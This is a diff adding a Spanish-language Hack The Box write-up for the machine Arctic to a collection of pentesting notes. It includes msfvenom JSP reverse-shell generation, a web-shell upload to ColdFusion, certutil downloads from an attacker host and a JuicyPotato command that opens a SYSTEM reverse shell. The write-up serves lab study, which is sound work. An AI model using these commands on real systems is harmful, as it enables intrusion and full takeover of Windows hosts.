@@ -48,6 +48,7 @@ máquinas y pasa las notas en crudo; el agente las enriquece y documenta.
    - 6.6 [Admirer (HTB) — Adminer + PYTHONPATH hijack → SUID bash](#66-admirer-htb--adminer--pythonpath-hijack--suid-bash)
    - 6.7 [Analytics (eWPT) — Docker fingerprinting + fuzzing + proxies](#67-analytics-ewpt--docker-fingerprinting--fuzzing--proxies)
    - 6.8 [Antique (HTB) — SNMP + telnet + DirtyPipe + chisel + CUPS](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
+   - 6.9 [Arctic (HTB) — ColdFusion JSP RCE + JuicyPotato (SeImpersonate)](#69-arctic-htb--coldfusion-jsp-rce--juicypotato-seimpersonate)
 7. [Windows / Active Directory](#7-windows--active-directory)
    - 7.1 [Enumeración SMB](#71-enumeración-smb-escaneo-de-máquinas-windows)
    - 7.2 [Group Policy Preferences](#72-group-policy-preferences-groupxml--gpp-decrypt)
@@ -1287,6 +1288,59 @@ curl -s -X GET http://<ip>:<port>/admin/log/error_log
 ```
 Al apuntar el log de errores a `/etc/passwd` y leerlo vía el endpoint de admin, se logra
 ejecución de comandos de sistema → **acceso a root**.
+
+
+
+## 6.9 Arctic (HTB) — ColdFusion JSP RCE + JuicyPotato (SeImpersonate)
+
+Máquina **Arctic** (HTB): RCE en **Adobe ColdFusion** vía JSP reverse shell y escalada
+local con **JuicyPotato** aprovechando `SeImpersonatePrivilege`.
+
+### 6.9.1 Recon: searchsploit + path traversal + crackstation
+- Escanear puertos; buscar exploits conocidos con `searchsploit`.
+- Se encuentra un **path traversal** y, en **Crackstation**, se crackean las contraseñas.
+
+### 6.9.2 ColdFusion RCE con JSP reverse shell (msfvenom)
+Se intenta explotar la plataforma **ColdFusion** de Adobe. Generar payload JSP:
+```bash
+msfvenom -l payloads | grep jsp
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=<tu_ip> LPORT=<tu_puerto> -f jsp -o shell.jsp
+```
+El archivo `shell.jsp` es el web shell malicioso. Se sube a la ruta vulnerable y se invoca
+para obtener la reverse shell. Del lado del atacante, en escucha:
+```bash
+rlwrap nc -nlvp 443
+```
+
+### 6.9.3 Enumeración de Windows y búsqueda de la flag
+```bat
+cd C:\
+dir /r /s user.txt        # busca recursivamente archivos .txt (la flag)
+whoami /priv              # muestra los privilegios del usuario actual
+```
+Se observa que se tiene **SeImpersonatePrivilege**.
+
+### 6.9.4 Escalada con JuicyPotato
+Se usan **JuicyPotato** y el `nc.exe` de **eternallybored** (Windows). En `C:\Windows\Temp`
+se crea la carpeta de trabajo y un servidor HTTP para pasar los `.exe`:
+```bat
+mkdir C:\Windows\Temp\Privesc
+```
+```bash
+# atacante:
+python3 -m http.server 8000
+# víctima (descarga los binarios):
+certutil.exe -f -urlcache -split http://<tu_ip>:8000/<archivo.exe>
+```
+Ejecutar JuicyPotato (renombrado `JP.exe`) para escalar:
+```bat
+.\JP.exe -t * -l <port> -p C:\Windows\System32\cmd.exe -a "/c C:\Windows\Temp\Privesc\JP.exe -e cmd <tu_ip> <puerto_de_escucha>"
+```
+Y en el atacante:
+```bash
+nc -nlvp <puerto_de_escucha>
+```
+Esto lanza `cmd` como **administrador** (SYSTEM vía SeImpersonate).
 
 
 # 7. Windows / Active Directory
